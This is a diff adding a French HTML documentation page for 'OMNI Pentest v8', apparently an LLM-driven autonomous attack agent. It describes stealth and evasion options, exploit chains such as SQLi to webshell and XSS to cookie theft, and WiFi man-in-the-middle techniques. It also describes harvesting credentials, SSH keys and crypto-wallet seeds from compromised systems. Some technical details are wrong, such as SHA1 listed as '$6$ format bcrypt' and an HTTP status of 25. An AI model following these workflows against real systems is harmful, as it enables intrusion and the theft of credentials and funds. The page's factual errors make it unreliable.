@@ -1,0 +1,1650 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="description" content="Documentation complète OMNI Pentest - Guide détaillé de toutes les fonctionnalités">
+  <title>Documentation Complète - OMNI Pentest v8</title>
+  <link rel="stylesheet" href="css/style.css">
+  <style>
+    .doc-nav { display: flex; gap: 1rem; margin-bottom: 2rem; flex-wrap: wrap; }
+    .doc-nav button {
+      padding: 0.75rem 1.5rem;
+      background: var(--bg-card);
+      border: 2px solid var(--border-dark);
+      color: var(--text-primary);
+      cursor: pointer;
+      border-radius: 4px;
+      transition: all 0.3s;
+    }
+    .doc-nav button.active {
+      background: var(--cyan);
+      color: #000;
+      border-color: var(--cyan);
+    }
+    .doc-nav button:hover { border-color: var(--cyan); }
+    .doc-section { display: none; }
+    .doc-section.active { display: block; }
+    .subsection { margin: 2.5rem 0; padding-left: 1rem; border-left: 3px solid var(--cyan); }
+    .code-box {
+      background: var(--bg-card);
+      border: 1px solid var(--border-dark);
+      padding: 1rem;
+      border-radius: 4px;
+      color: var(--success);
+      overflow-x: auto;
+      margin: 1rem 0;
+      font-size: 0.9rem;
+    }
+    .feature-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(280px, 1fr)); gap: 1.5rem; margin: 1.5rem 0; }
+    .feature-card { background: var(--bg-card); border: 1px solid var(--border-dark); padding: 1.5rem; border-radius: 4px; }
+    .feature-card h4 { color: var(--cyan); margin-bottom: 0.5rem; }
+    .warning { background: rgba(255, 165, 0, 0.1); border-left: 4px solid #ffa500; padding: 1rem; margin: 1rem 0; border-radius: 4px; }
+    .success { background: rgba(0, 255, 100, 0.1); border-left: 4px solid var(--success); padding: 1rem; margin: 1rem 0; border-radius: 4px; }
+    .blog-post { background: var(--bg-card); border: 1px solid var(--border-dark); padding: 2rem; margin: 2rem 0; border-radius: 4px; }
+    .blog-meta { color: var(--cyan); font-size: 0.9rem; margin-bottom: 1rem; }
+    .toc { background: var(--bg-card); border: 1px solid var(--border-dark); padding: 1.5rem; border-radius: 4px; margin: 2rem 0; }
+    .toc ul { list-style: none; padding-left: 0; }
+    .toc li { padding: 0.5rem 0; }
+    .toc a { color: var(--cyan); text-decoration: none; }
+    .toc a:hover { text-decoration: underline; }
+  </style>
+</head>
+<body>
+  <nav class="navbar">
+    <div class="container">
+      <div class="logo"><span class="logo-icon">◆</span> <span class="logo-text">OMNI</span><span class="logo-subtitle">by Paranoid Tech</span></div>
+      <ul class="nav-links">
+        <li><a href="index.html">Accueil</a></li>
+        <li><a href="index.html#features">Capacités</a></li>
+        <li><a href="download.html">Télécharger</a></li>
+        <li><a href="about.html">À Propos</a></li>
+        <li><a href="https://github.com/cyberworld7500/omni" target="_blank" class="btn-github">★ GitHub</a></li>
+      </ul>
+    </div>
+  </nav>
+
+  <section class="hero" style="padding: 60px 0 40px;">
+    <div class="container">
+      <h1 style="font-size: 2.5rem;">📚 Documentation Complète OMNI v8</h1>
+      <p class="hero-description">Guide détaillé de toutes les fonctionnalités, modules et chaînes d'exploitation</p>
+    </div>
+  </section>
+
+  <section style="padding: 40px 0;">
+    <div class="container">
+      <!-- Navigation des onglets -->
+      <div class="doc-nav">
+        <button class="doc-btn active" onclick="switchTab('quickstart')">⚡ Quick Start</button>
+        <button class="doc-btn" onclick="switchTab('agent')">🤖 Agent OMNI</button>
+        <button class="doc-btn" onclick="switchTab('wifi')">📡 WiFi MITM</button>
+        <button class="doc-btn" onclick="switchTab('masscrack')">💥 Masscrack</button>
+        <button class="doc-btn" onclick="switchTab('subdomain')">🔍 Subdomain</button>
+        <button class="doc-btn" onclick="switchTab('hashing')">🔐 Hashing/Cracking</button>
+        <button class="doc-btn" onclick="switchTab('chains')">⛓️ Exploitation Chains</button>
+        <button class="doc-btn" onclick="switchTab('blog')">📝 Blog Détaillé</button>
+      </div>
+
+      <!-- ====== QUICK START ====== -->
+      <div id="quickstart" class="doc-section active">
+        <h2 style="color: var(--cyan); margin-bottom: 2rem;">⚡ Démarrage Rapide</h2>
+
+        <div class="subsection">
+          <h3>Prérequis</h3>
+          <ul style="list-style: none; margin: 1rem 0;">
+            <li style="padding: 0.5rem 0;">✓ <strong>Node.js 18+</strong> - Runtime JavaScript</li>
+            <li style="padding: 0.5rem 0;">✓ <strong>16GB RAM</strong> - Pour modèle Mistral 7B local</li>
+            <li style="padding: 0.5rem 0;">✓ <strong>Linux/macOS/Windows</strong> - Multi-plateforme</li>
+            <li style="padding: 0.5rem 0;">✓ <strong>Ollama</strong> - Pour exécution LLM locale (optionnel)</li>
+          </ul>
+        </div>
+
+        <div class="subsection">
+          <h3>Installation en 5 Minutes</h3>
+          <div class="code-box">
+# 1. Cloner le dépôt
+git clone https://github.com/cyberworld7500/omni.git
+cd omni
+
+# 2. Installer dépendances
+npm install
+
+# 3. Configurer .env (optionnel)
+cp .env.example .env
+# Éditer .env avec vos clés API
+
+# 4. Lancer OMNI
+npm start https://target.com
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Modes de Lancement</h3>
+          <div class="code-box">
+# Mode CLI (headless - sans interface)
+node omni-agent-v6.js https://target.com --headless
+
+# Mode GUI Web (interface interactive)
+node omni-gui.js
+# Accéder: http://localhost:3000
+
+# Mode Telegram Bot (contrôle à distance)
+TELEGRAM_BOT_TOKEN=xxx node telegram-bot.js
+
+# Mode Worker (tâches en arrière-plan)
+node omni-worker.js
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Configuration .env</h3>
+          <div class="code-box">
+# LLM Configuration
+OLLAMA_BASE_URL=http://localhost:11434
+OLLAMA_MODEL=mistral
+OPENROUTER_API_KEY=sk-xxx  # Alternative cloud
+
+# Système
+MAX_CONCURRENT_TASKS=8
+GUI_PORT=3000
+HEADLESS=false
+
+# Telegram (optionnel)
+TELEGRAM_BOT_TOKEN=xxx
+TELEGRAM_CHAT_ID=xxx
+
+# Stealth
+PROXY_LIST=proxies.txt
+USER_AGENT_LIST=ua.txt
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Options CLI</h3>
+          <div class="code-box">
+node omni-agent-v6.js &lt;target&gt; [options]
+
+Options:
+  --headless           Mode sans GUI
+  --stealth           Activer toutes couches évasion
+  --no-chain          Ignorer chaînage exploits
+  --scope file.txt     Respecter scope file
+  --timeout 3600       Durée max scan (secondes)
+  --concurrency 16     Tâches parallèles
+  --no-stealth        Désactiver evasion (test interne)
+  --verbose           Logs détaillés
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Fichiers de Sortie</h3>
+          <div class="feature-grid">
+            <div class="feature-card">
+              <h4>📄 Rapports JSON</h4>
+              <p><code>./reports/orchestrator_*.json</code><br>Données structurées, parsable programmatiquement</p>
+            </div>
+            <div class="feature-card">
+              <h4>📊 Rapports HTML</h4>
+              <p><code>./reports/orchestrator_*.html</code><br>Rapport CISO qualité production</p>
+            </div>
+            <div class="feature-card">
+              <h4>🔐 Credentials</h4>
+              <p><code>./output/extracted/</code><br>Mots de passe, clés API, tokens</p>
+            </div>
+            <div class="feature-card">
+              <h4>💰 Wallets</h4>
+              <p><code>./output/wallets/</code><br>Clés crypto détectées</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="success">
+          <strong>✅ Installation réussie?</strong> Lancer: <code>curl http://localhost:3000</code> ou <code>curl http://localhost:11434/api/tags</code>
+        </div>
+      </div>
+
+      <!-- ====== AGENT OMNI ====== -->
+      <div id="agent" class="doc-section">
+        <h2 style="color: var(--cyan); margin-bottom: 2rem;">🤖 Agent OMNI Pentest v1.0</h2>
+
+        <div class="warning">
+          <strong>⚠️ Mémoire Persistante:</strong> L'agent apprend automatiquement de chaque scan et s'améliore au fil du temps!
+        </div>
+
+        <div class="subsection">
+          <h3>Vue d'ensemble</h3>
+          <p>L'Agent OMNI est un système autonome entrainé sur <strong>60+ techniques de pentesting</strong> avec apprentissage automatique.</p>
+          <ul style="list-style-position: inside; margin: 1rem 0; line-height: 1.8;">
+            <li><strong>Mémoire Persistante:</strong> Stocke tous les findings dans <code>.omni-agent-memory.json</code></li>
+            <li><strong>Apprentissage Multi-Sessions:</strong> S'améliore après 2+ scans</li>
+            <li><strong>Chaînes Auto-Générées:</strong> 4 chaînes d'exploitation (SQLi→RCE, XSS→SessionHijack, etc)</li>
+            <li><strong>Scoring Intelligent:</strong> Recommande techniques prioritaires basées sur succès/échecs</li>
+            <li><strong>Export/Import:</strong> Transférer la mémoire entre sessions</li>
+          </ul>
+        </div>
+
+        <div class="subsection">
+          <h3>Commandes Principales</h3>
+          <div class="code-box">
+# Lancer un scan
+node omni-pentest-agent.js scan http://target.com
+
+# Apprentissage à partir des findings
+node omni-pentest-agent.js learn
+
+# Générer rapport complet
+node omni-pentest-agent.js report
+
+# Afficher état mémoire
+node omni-pentest-agent.js memory
+
+# Recommandations optimales
+node omni-pentest-agent.js strategy http://target.com
+
+# Exporter mémoire
+node omni-pentest-agent.js export backup.json
+
+# Importer mémoire sauvegardée
+node omni-pentest-agent.js import backup.json
+
+# Réinitialiser complètement
+node omni-pentest-agent.js clear-memory
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>60+ Techniques Entraînées</h3>
+          <div class="feature-grid">
+            <div class="feature-card">
+              <h4>💉 Injection</h4>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>SQL Injection (7 variantes)</li>
+                <li>Command Injection</li>
+                <li>LDAP Injection</li>
+                <li>NoSQL Injection</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>🔓 Authentification</h4>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>Broken Authentication</li>
+                <li>Weak Password</li>
+                <li>Session Fixation</li>
+                <li>JWT Bypass</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>📂 Traversal</h4>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>Path Traversal (LFI)</li>
+                <li>Remote File Inclusion (RFI)</li>
+                <li>XXE Injection</li>
+                <li>Directory Listing</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>✂️ XSS</h4>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>Reflected XSS</li>
+                <li>Stored XSS</li>
+                <li>DOM-based XSS</li>
+                <li>Mutation XSS</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>💼 Business Logic</h4>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>Price Manipulation</li>
+                <li>Race Conditions</li>
+                <li>Privilege Escalation</li>
+                <li>Access Control Bypass</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>🔗 Autres</h4>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>Insecure Deserialization</li>
+                <li>SSRF</li>
+                <li>Broken CORS</li>
+                <li>Open Redirects</li>
+              </ul>
+            </div>
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>🧠 Cycle d'Apprentissage</h3>
+          <div class="code-box">
+SCAN → FINDINGS (mémoire) → PATTERNS → STRATEGY → ADAPTATION
+
+Étape 1: SCAN
+  Agent lance scan sur cible
+  Détecte vulnérabilités
+
+Étape 2: FINDINGS STOCKÉS
+  Tous les findings enregistrés en mémoire persistante
+  Catégorisés par type/sévérité
+
+Étape 3: PATTERNS (après 2+ scans)
+  Identifie patterns récurrents
+  Calcule sévérité moyenne par technique
+  Détecte corrélations
+
+Étape 4: STRATEGY ADAPTÉE
+  Recommande techniques prioritaires
+  Évite techniques échouées
+  Ordonne par probabilité de succès
+
+Étape 5: PROCHAINE SCAN
+  Utilise stratégie apprise
+  Améliore taux de succès
+  Cycle recommence
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Mémoire Persistante (.omni-agent-memory.json)</h3>
+          <div class="code-box">
+{
+  "targets": [              # Cibles scannées
+    {
+      "url": "http://target.com",
+      "timestamp": "2026-07-02T14:30:00Z",
+      "status": "completed"
+    }
+  ],
+  "findings": [             # Toutes vulnérabilités
+    {
+      "type": "SQL_INJECTION",
+      "severity": "CRITICAL",
+      "title": "Union-Based SQLi on ?id parameter",
+      "technique": "UNION_BASED_SQLI"
+    }
+  ],
+  "successful_techniques": [  # Techniques réussies
+    "SQL_INJECTION", "XSS_STORED", "BROKEN_AUTH"
+  ],
+  "failed_techniques": [],     # Techniques échouées
+  "learned_patterns": [        # Patterns identifiés
+    {
+      "type": "SQL_INJECTION",
+      "frequency": 5,
+      "avg_severity": 4.8
+    }
+  ]
+}
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>4 Chaînes d'Exploitation Auto-Générées</h3>
+          <div class="feature-grid">
+            <div class="feature-card">
+              <h4>🔗 SQLi → RCE</h4>
+              <p><strong>Probabilité:</strong> 75%</p>
+              <p><strong>Impact:</strong> CRITICAL</p>
+              <p>Détecte SQL Injection → propose webshell → RCE complet</p>
+            </div>
+            <div class="feature-card">
+              <h4>🔗 XSS → Session Hijack</h4>
+              <p><strong>Probabilité:</strong> 85%</p>
+              <p><strong>Impact:</strong> HIGH</p>
+              <p>Détecte XSS stocké → voleur cookies → Accès admin</p>
+            </div>
+            <div class="feature-card">
+              <h4>🔗 LFI → RCE</h4>
+              <p><strong>Probabilité:</strong> 65%</p>
+              <p><strong>Impact:</strong> CRITICAL</p>
+              <p>Détecte LFI → inclut logs → Code exécuté</p>
+            </div>
+            <div class="feature-card">
+              <h4>🔗 Weak Auth → PrivEsc</h4>
+              <p><strong>Probabilité:</strong> 90%</p>
+              <p><strong>Impact:</strong> CRITICAL</p>
+              <p>Détecte auth faible → escalade privilèges</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="success">
+          <strong>✅ Workflow Recommandé:</strong><br>
+          Session 1: <code>omni-agent scan http://target.com</code> → <code>omni-agent report</code> → <code>omni-agent export day1.json</code><br>
+          Session 2: <code>omni-agent import day1.json</code> → <code>omni-agent learn</code> → <code>omni-agent strategy http://target.com</code>
+        </div>
+      </div>
+
+      <!-- ====== WIFI MITM ====== -->
+      <div id="wifi" class="doc-section">
+        <h2 style="color: var(--cyan); margin-bottom: 2rem;">📡 WiFi MITM - Man-In-The-Middle</h2>
+
+        <div class="warning">
+          <strong>⚠️ Légalité:</strong> À utiliser UNIQUEMENT sur réseaux autorisés. Hacker le WiFi d'autrui est <strong>ILLÉGAL</strong>.
+        </div>
+
+        <div class="subsection">
+          <h3>Qu'est-ce que le WiFi MITM?</h3>
+          <p>Le Man-In-The-Middle (MITM) sur WiFi consiste à s'interposer entre deux clients et le routeur pour:</p>
+          <ul style="list-style-position: inside; margin: 1rem 0; line-height: 1.8;">
+            <li><strong>Sniffer le trafic:</strong> Voir mots de passe, cookies, données sensibles</li>
+            <li><strong>Modifier les requêtes:</strong> Injecter du code malveillant</li>
+            <li><strong>Usurper l'identité:</strong> Usurper les credentials détectés</li>
+            <li><strong>Accéder aux services:</strong> Session hijacking, account takeover</li>
+          </ul>
+        </div>
+
+        <div class="subsection">
+          <h3>Architecture du Système OMNI WiFi MITM</h3>
+          <div class="code-box">
+┌─────────────┐
+│ WiFi Client │
+│ (Victim)    │
+└──────┬──────┘
+       │ Trafic
+       ▼
+┌─────────────────────────┐
+│  OMNI WiFi MITM Engine  │
+├─────────────────────────┤
+│ • Sniffer (ARP spoofing)│
+│ • Packet Injector       │
+│ • Protocol Parser       │
+│ • Credential Extractor  │
+│ • Session Hijacker      │
+└──────────┬──────────────┘
+           │
+       ▼ Analyze
+  ┌──────────────┐
+  │ Findings:    │
+  │ • Passwords  │
+  │ • Tokens     │
+  │ • Sessions   │
+  │ • API Keys   │
+  └──────────────┘
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Capture Détaillée du Trafic</h3>
+          <div class="feature-grid">
+            <div class="feature-card">
+              <h4>HTTP - Non Chiffré</h4>
+              <p>Capture complète des requêtes</p>
+              <ul style="font-size: 0.9rem;">
+                <li>✓ Mots de passe clairs</li>
+                <li>✓ Cookies de session</li>
+                <li>✓ Données formulaires</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>HTTPS - Partiellement Visible</h4>
+              <p>Métadonnées accessibles</p>
+              <ul style="font-size: 0.9rem;">
+                <li>✓ Domaines/URLs</li>
+                <li>✓ Timing (probabilités)</li>
+                <li>✓ Taille paquets</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>DNS - Complètement Visible</h4>
+              <p>Tous les requêtes DNS</p>
+              <ul style="font-size: 0.9rem;">
+                <li>✓ Sites visités</li>
+                <li>✓ Domaines testés</li>
+                <li>✓ Infrastructure cible</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>FTP/Telnet - Non Chiffré</h4>
+              <p>Cristal clair</p>
+              <ul style="font-size: 0.9rem;">
+                <li>✓ Credentials accès</li>
+                <li>✓ Commandes</li>
+                <li>✓ Fichiers transférés</li>
+              </ul>
+            </div>
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Modes d'Attaque WiFi</h3>
+          <div class="code-box">
+1. ARP SPOOFING
+   - Se faire passer pour le routeur (gateway)
+   - Tous les paquets passent par l'attaquant
+   - Visible au niveau physique (MAC address)
+
+2. DNS SPOOFING
+   - Répondre aux requêtes DNS avec IP attaquant
+   - Redirection vers serveur attaquant
+   - Transparent pour l'utilisateur
+
+3. SSL STRIPPING
+   - Intercepter le HTTPS upgrade
+   - Forcer la connexion en HTTP
+   - Capture des données "chiffrées"
+
+4. EVIL TWIN (Rogue Access Point)
+   - Créer un faux WiFi avec même SSID
+   - Les clients se connectent naturellement
+   - Accès total au trafic client
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Extraction Automatique de Credentials</h3>
+          <p>OMNI capture automatiquement:</p>
+          <div class="feature-grid">
+            <div class="feature-card">
+              <h4>🔑 Authentification Web</h4>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>Credentials formulaires HTTP</li>
+                <li>Basic Auth headers</li>
+                <li>Bearer tokens JWT</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>📱 Services Mobiles</h4>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>API credentials</li>
+                <li>OAuth tokens</li>
+                <li>Refresh tokens</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>💻 Accès à Distance</h4>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>SSH credentials</li>
+                <li>RDP credentials</li>
+                <li>FTP credentials</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>🔐 Données Sensibles</h4>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>Numéros de carte</li>
+                <li>API keys</li>
+                <li>Configuration personnelle</li>
+              </ul>
+            </div>
+          </div>
+        </div>
+
+        <div class="success">
+          <strong>✅ Cas d'Usage Légal:</strong> Tests de pénétration autorisés de votre propre infrastructure WiFi pour évaluer la sécurité interne.
+        </div>
+      </div>
+
+      <!-- ====== MASSCRACK ====== -->
+      <div id="masscrack" class="doc-section">
+        <h2 style="color: var(--cyan); margin-bottom: 2rem;">💥 Masscrack v7.0 - Extraction Multi-Source</h2>
+
+        <div class="subsection">
+          <h3>Vue d'ensemble Masscrack</h3>
+          <p><strong>Masscrack</strong> est le moteur d'extraction de credentials ultra-rapide de OMNI. Il cible <strong>100+ types de données</strong> sur la cible.</p>
+          <ul style="list-style-position: inside; margin: 1rem 0; line-height: 1.8;">
+            <li><strong>Multi-Source:</strong> Sources fichiers, BD, registre, mémoire</li>
+            <li><strong>Multi-Format:</strong> Plaintext, base64, encodé, hashé</li>
+            <li><strong>Multi-Tool:</strong> 25+ formats extractibles</li>
+            <li><strong>Speed Optimized:</strong> Parallelisation massive</li>
+          </ul>
+        </div>
+
+        <div class="subsection">
+          <h3>Sources d'Extraction Masscrack</h3>
+          <div class="feature-grid">
+            <div class="feature-card">
+              <h4>📁 Fichiers Credentials</h4>
+              <p>Fichiers texte, CSV, JSON contenant credentials</p>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>.env files</li>
+                <li>config.php</li>
+                <li>credentials.txt</li>
+                <li>users.csv</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>🗄️ Bases de Données</h4>
+              <p>Extraction depuis BD compromises</p>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>MySQL/MariaDB</li>
+                <li>PostgreSQL</li>
+                <li>SQLite</li>
+                <li>MongoDB</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>🔐 Système Fichiers</h4>
+              <p>Fichiers systèmes sensibles</p>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>/etc/passwd</li>
+                <li>/etc/shadow</li>
+                <li>SAM database (Windows)</li>
+                <li>.ssh keys</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>🌐 Fichiers Web</h4>
+              <p>Configuration applicatives</p>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>wp-config.php</li>
+                <li>settings.php</li>
+                <li>.htaccess</li>
+                <li>web.config</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>💾 Mémoire/Cache</h4>
+              <p>Données en RAM</p>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>Credentials en mémoire</li>
+                <li>Redis cache</li>
+                <li>Memcached</li>
+                <li>Session store</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>🔑 Clés Cryptographiques</h4>
+              <p>Clés de chiffrement trouvées</p>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>Private SSH keys</li>
+                <li>API keys</li>
+                <li>Encryption keys</li>
+                <li>Wallet seeds</li>
+              </ul>
+            </div>
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Moteurs d'Extraction Masscrack</h3>
+          <div class="code-box">
+1. PLAINTEXT EXTRACTOR
+   - Détecte patterns mots de passe
+   - Regex patterns email:password
+   - Base64 decoded extraction
+
+2. DATABASE DUMPER
+   - Connexion BD directe
+   - Export tables utilisateurs
+   - Dump complet schéma
+
+3. FILE SCANNER
+   - LFI/RFI pour fichiers .env
+   - Configuration parser
+   - Comment string extractor
+
+4. WALLET HUNTER
+   - Détecte clés Bitcoin/Ethereum
+   - Mnemonics BIP39/12 words
+   - Private key format recognition
+
+5. HASH CRAWLER
+   - Détecte hashes (MD5, SHA1, etc)
+   - Format identification
+   - Pass rainbow table lookup
+
+6. API KEY DETECTOR
+   - Patterns API keys
+   - AWS access keys
+   - Google API keys
+   - GitHub tokens
+
+7. REGISTRAR PARSER (Windows)
+   - HKEY_LOCAL_MACHINE registry
+   - Cached credentials
+   - RDP sessions
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Formats Extractibles (100+)</h3>
+          <div class="code-box">
+PLAINTEXT:
+  ✓ Username:Password pairs
+  ✓ Email:Password
+  ✓ Base64 encoded credentials
+
+HASHES:
+  ✓ MD5 ($1$ format)
+  ✓ SHA1 ($6$ format bcrypt)
+  ✓ SHA256/512
+  ✓ scrypt, PBKDF2
+
+FILES:
+  ✓ .env variables
+  ✓ config.php database config
+  ✓ /etc/passwd format
+  ✓ /etc/shadow format
+
+DEV/API:
+  ✓ AWS Access Keys (AKIA...)
+  ✓ GitHub personal tokens
+  ✓ Slack bot tokens
+  ✓ Google Cloud keys (json)
+  ✓ Stripe public/secret keys
+
+CRYPTO:
+  ✓ Private keys (0x format)
+  ✓ BIP39 mnemonics (12/24 words)
+  ✓ WIF (Wallet Import Format)
+  ✓ Ledger/Trezor seeds
+
+DATABASE:
+  ✓ MySQL user:password:hash
+  ✓ PostgreSQL credentials
+  ✓ MongoDB connection strings
+  ✓ Redis AUTH passwords
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Workflow Extraction Masscrack</h3>
+          <div class="code-box">
+Cible trouvée
+    ↓
+RECONNAISSANCE (QW est sur la cible?)
+    ↓
+SCAN FICHIERS & BD (Où sont les credentials?)
+    ↓
+EXTRACTION (Récupérer credentials)
+    ├─ Plaintext extraction
+    ├─ Base64 decode
+    ├─ Database dump
+    └─ File parsing
+    ↓
+NETTOYAGE (Format unifié)
+    ├─ Regex extraction
+    ├─ Validation format
+    └─ Deduplication
+    ↓
+ENRICHISSEMENT (Contexte)
+    ├─ Type identification
+    ├─ Service detection
+    └─ Triage priorité
+    ↓
+OUTPUT (Rapport structuré)
+    ├─ Plaintext: ./output/extracted/credentials.txt
+    ├─ JSON: ./output/extracted/credentials.json
+    ├─ Wallets: ./output/wallets/
+    └─ Reports: ./output/reports/
+          </div>
+        </div>
+
+        <div class="success">
+          <strong>✅ Vol Fichier .env:</strong> <code>140+ credentials</code> typiquement extraits d'une BD WordPress compromise
+        </div>
+      </div>
+
+      <!-- ====== SUBDOMAIN ENUMERATION ====== -->
+      <div id="subdomain" class="doc-section">
+        <h2 style="color: var(--cyan); margin-bottom: 2rem;">🔍 Subdomain Enumeration - Reconnaissance</h2>
+
+        <div class="subsection">
+          <h3>Qu'est-ce que la Reconnaissance Subdomains?</h3>
+          <p>L'énumération de subdomains consiste à <strong>découvrir tous les subdomains</strong> d'une organisation cible. Exemples:</p>
+          <ul style="list-style-position: inside; margin: 1rem 0; line-height: 1.8;">
+            <li><strong>api.example.com</strong> - API backend</li>
+            <li><strong>admin.example.com</strong> - Panel administrateur</li>
+            <li><strong>staging.example.com</strong> - Environnement staging</li>
+            <li><strong>dev.example.com</strong> - Environnement développement</li>
+            <li><strong>cdn.example.com</strong> - CDN content delivery</li>
+            <li><strong>vpn.example.com</strong> - VPN access</li>
+            <li><strong>mail.example.com</strong> - Serveur mail</li>
+          </ul>
+        </div>
+
+        <div class="subsection">
+          <h3>Importance Stratégique</h3>
+          <p>Les subdomains révèlent:</p>
+          <div class="feature-grid">
+            <div class="feature-card">
+              <h4>🎯 Surface d'Attaque</h4>
+              <p>Multiplicité de points d'entrée possibles</p>
+            </div>
+            <div class="feature-card">
+              <h4>🏗️ Architecture</h4>
+              <p>Structure infrastructure (api, admin, staging, etc)</p>
+            </div>
+            <div class="feature-card">
+              <h4>🔓 Accès Faible</h4>
+              <p>Subdomains staging/dev souvent moins sécurisés</p>
+            </div>
+            <div class="feature-card">
+              <h4>🔑 Secrets</h4>
+              <p>Endpoints sensibles non-listés publiquement</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Techniques d'Énumération OMNI</h3>
+          <div class="code-box">
+1. BRUTE FORCE (Wordlist)
+   - Dictionnaire de 100,000+ subdomains courants
+   - Test parallélisé (500+ concurrent requests)
+   - Filtrage NXDOMAIN automatique
+
+2. ZONE TRANSFER (AXFR)
+   - Zone transfer si mal configuré
+   - Obtient tous les records DNS
+   - Complètement discrètement en 1 requête
+
+3. PASSIVE RECONNAISSANCE
+   - Certificate Transparency logs (crt.sh)
+   - Shodan.io API queries
+   - Archive.org snapshots
+   - Aucune connexion directe à la cible
+
+4. DNS RECONNAISSANCE
+   - MX records
+   - SPF records
+   - DKIM configuration
+   - CAA records
+
+5. REVERSE DNS LOOKUP
+   - IP range scanning de la cible
+   - Reverse DNS de tous les IPs
+   - Découvre subdomains hébergés
+
+6. PERMUTATION ANALYSIS
+   - Sous-niveaux (sub.domain.example.com)
+   - Wildcards (*.example.com)
+   - Zone delegation
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Résultats Énumération Typical</h3>
+          <div class="feature-grid">
+            <div class="feature-card">
+              <h4>📊 Statistics</h4>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>Trouvé: 47 subdomains</li>
+                <li>Actifs: 32 (68%)</li>
+                <li>Timeout: 8 (17%)</li>
+                <li>NXDOMAIN: 7 (15%)</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>🎯 Cibles Prioritaires</h4>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>admin.example.com - CRITICAL</li>
+                <li>api-v1.example.com - HIGH</li>
+                <li>staging.example.com - MEDIUM</li>
+                <li>cdn.example.com - LOW</li>
+              </ul>
+            </div>
+            <div class="feature-card">
+              <h4>🔍 Reconnaissance</h4>
+              <ul style="font-size: 0.9rem; margin: 0.5rem 0;">
+                <li>IP addresses: 9 uniques</li>
+                <li>Port ouvert: 3000, 8080, 443</li>
+                <li>Technologies: nginx, Apache, IIS</li>
+                <li>WAF: CloudFlare detected</li>
+              </ul>
+            </div>
+          </div>
+        </div>
+
+        <div class="subsection">
+          <h3>Sortie d'Énumération</h3>
+          <div class="code-box">
+./reports/subdomains.txt
+────────────────────────────────────────
+api.example.com              |  IP: 192.168.1.5    | Status: 200 | Apache
+admin.example.com            |  IP: 192.168.1.10   | Status: 401 | nginx
+staging.example.com          |  IP: 10.0.0.5       | Status: 200 | Apache (DEBUG MODE)
+cdn.example.com              |  IP: 203.0.113.1    | Status: 301 | CloudFlare
+dev.example.com              |  IP: 192.168.1.15   | Status: 200 | Apache (Git exposed!)
+mail.example.com             |  IP: 192.168.1.20   | Status: 25  | Postfix
+vpn.example.com              |  IP: 192.168.1.25   | Status: 443 | OpenVPN
+
+Priority matrix:
+🔴 CRITICAL: admin, dev (source code exposed!)
+🟠 HIGH: api, staging
+🟡 MEDIUM: mail, vpn
+🟢 LOW: cdn
+          </div>
+        </div>
+
+        <div class="success">
+          <strong>✅ Découverte Rapide:</strong> Enumération complète: ~2-3 minutes sur target moyen. Découvertes typiques: 30-50 subdomains vivants
+        </div>
+      </div>
+
+      <!-- ====== HASHING/CRACKING ====== -->
+      <div id="hashing" class="doc-section">
